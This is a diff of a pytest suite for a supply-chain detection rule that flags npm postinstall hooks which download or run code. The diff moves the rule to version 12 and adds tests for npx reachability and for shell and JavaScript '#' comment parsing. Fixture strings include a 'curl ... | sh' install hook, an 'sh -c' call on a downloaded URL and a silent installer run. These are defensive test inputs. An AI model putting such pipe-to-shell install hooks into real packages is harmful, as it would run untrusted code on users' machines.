@@ -197,7 +197,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +279,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +452,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -586,6 +586,63 @@ def test_npx_in_a_loaded_file_counts_only_at_load() -> None:
     assert RULE.evaluate_code(hooked(in_entry, hook="node bin/spaces-postinstall.js"))
 
 
+def npx_snippets(
+    files: dict[str, bytes], hook: str = "node bin/spaces-postinstall.js"
+) -> list[str]:
+    return [
+        e.snippet
+        for f in RULE.evaluate_code(hooked(files, hook=hook))
+        for e in f.evidence
+        if e.snippet and e.snippet.startswith("[npx]")
+    ]
+
+
+@pytest.mark.parametrize(
+    "entry",
+    [
+        b'require("./spaces.js").start(process.cwd());\n',
+        b'const spaces = require("./spaces.js");\nspaces.start(process.cwd());\n',
+        b'const { start } = require("./spaces");\nstart(process.cwd());\n',
+        b'const { start: go } = require("./spaces.js");\nmain();\nfunction main() { go(); }\n',
+        b'import { start } from "./spaces.js";\nawait start(".");\n',
+        b'import * as spaces from "./spaces.js";\nspaces.start(".");\n',
+        b'const spaces = require("./spaces.js")\n  .start(".");\n',
+        b'module.exports = require("./spaces.js");\n',
+        b'const s = require(require("path").join(__dirname, "spaces.js"));\n',
+        b'(async () => (await import("./spaces.js")).start("."))();\n',
+        # through a second loaded file: the entry only loads `lib.js`, whose top level calls in
+        b'require("./lib.js");\n',
+    ],
+)
+def test_npx_in_a_helper_the_install_code_calls_counts(entry: bytes) -> None:
+    """Ultrareview of #7, finding 5 (v12): an exported helper of a loaded file that install
+    code calls into runs its `npx` at install; v8 dropped it (not at load in its own file)."""
+    files = {
+        "bin/spaces-postinstall.js": entry,
+        "bin/spaces.js": SPACES,
+        "bin/lib.js": b'const s = require("./spaces.js");\ns.start(".");\n',
+    }
+    assert npx_snippets(files), entry
+
+
+@pytest.mark.parametrize(
+    "entry",
+    [
+        b'const spaces = require("./spaces.js");\nconsole.log("ready");\n',
+        b'require("./spaces.js");\nconsole.log("ready");\n',
+        b'"use strict";\nrequire("./spaces.js")\nconsole.log("ready")\n',
+        b'import "./spaces.js";\nconsole.log("ready");\n',
+        b'import spaces from "./spaces.js";\nconsole.log("ready");\n',
+        b'const { start } = require("./spaces.js");\nconsole.log("ready");\n',
+    ],
+)
+def test_npx_in_a_file_only_loaded_still_does_not_count(entry: bytes) -> None:
+    """W13d's cut (v8) stays: the postinstall loads `bin/spaces.js` but never calls into it,
+    so the CLI's `start` (and its `npx next start`) doesn't run at install."""
+    files = {"bin/spaces-postinstall.js": entry, "bin/spaces.js": SPACES}
+    assert npx_snippets(files) == [], entry
+
+
 # v9 (step 4 W15, option P): form continuity.
 
 OWN_URL = "https://github.com/kxorg/kx/releases/download/v{v}/kx-linux.tar.gz"
@@ -629,7 +686,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 11
+    assert finding.rule_version == 12
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -800,7 +857,63 @@ def test_a_hash_in_a_javascript_string_hides_no_download() -> None:
     """Review fix (v10): `HASH_COMMENT` blanked a minified line from `' # '` to its end."""
     code = b"const t=' # ';require('https').get('https://dl.example.invalid/x.tgz',r=>r);"
     assert forms(code) == ["fetch"]
-    assert forms(code, path="setup.sh") == []  # a shell `#` comment still ends the line
+    # v12: in a shell `' # '` is a quoted string, not a comment (the v10 test read it as one).
+    assert forms(code, path="setup.sh") == ["fetch"]
+    assert forms(b"true # https://dl.example.invalid/x.tgz\n", path="setup.sh") == []
+
+
+# Ultrareview of #7, finding 4 (v12): a `#` comment is blanked only where it is one.
+
+
+@pytest.mark.parametrize(
+    "code",
+    [
+        # the URL in the same one-line string as the `#`
+        b"require('https').get(' # https://dl.example.invalid/x.tgz'.slice(3), r => r);",
+        b'const u = "x # https://dl.example.invalid/x.tgz".split("# ")[1];\n'
+        b'require("https").get(u, (r) => r.pipe(process.stdout));\n',
+        # a `\\n` escape in a one-line string is no line of a document
+        b"const m='a\\n# https://dl.example.invalid/x.tgz';require('https').get(m.slice(4));",
+        # a regex literal before the URL on the same line
+        b"s.replace(/ # /g, ''); require('https').get('https://dl.example.invalid/x.tgz');",
+    ],
+)
+def test_a_hash_in_javascript_source_hides_no_download(code: bytes) -> None:
+    assert forms(code) == ["fetch"]
+
+
+def test_a_hash_comment_of_a_document_in_a_template_is_still_blanked() -> None:
+    """The cut v8 made for `@phnx-labs/agents-cli` stays: a `#` line, or a trailing `#`
+    comment, of a YAML or shell document kept in a multi-line template."""
+    meta = {**OWN, "repository": "https://github.com/phnx-labs/agi-cli"}
+    assert forms(AGENTS_YAML, manifest=meta) == []
+    own_line = AGENTS_YAML.replace(
+        b"agi-cli # yaml-language-server", b"agi-cli\n  # yaml-language-server"
+    )
+    assert forms(own_line, manifest=meta) == []
+    script = (
+        b'const https = require("https");\n'
+        b"const SCRIPT = `#!/bin/sh\n"
+        b"# from https://dl.example.invalid/x.tgz\n"
+        b"echo ok # https://dl.example.invalid/y.tgz\n`;\n"
+        b'https.get("https://api.example.invalid/ping");\n'
+    )
+    assert forms(script) == []
+
+
+@pytest.mark.parametrize(
+    ("script", "expected"),
+    [
+        (b'X=" # "; python3 -m kx_fetch https://dl.example.invalid/x.tgz\n', ["fetch"]),
+        (b"X=' # https://dl.example.invalid/x.tgz'; sh -c \"$X\"\n", ["fetch"]),
+        (b'X="a\\" # "; run https://dl.example.invalid/x.tgz\n', ["fetch"]),  # `\\"` escaped
+        (b"run --ok # https://dl.example.invalid/x.tgz\n", []),
+        (b'X="it\'s" # https://dl.example.invalid/x.tgz\n', []),
+        (b"# https://dl.example.invalid/x.tgz\n", []),
+    ],
+)
+def test_a_hash_in_shell_quotes_is_no_comment(script: bytes, expected: list[str]) -> None:
+    assert forms(script, path="setup.sh") == expected
 
 
 def test_npx_npm_exe_and_downloader_never_continue() -> None:
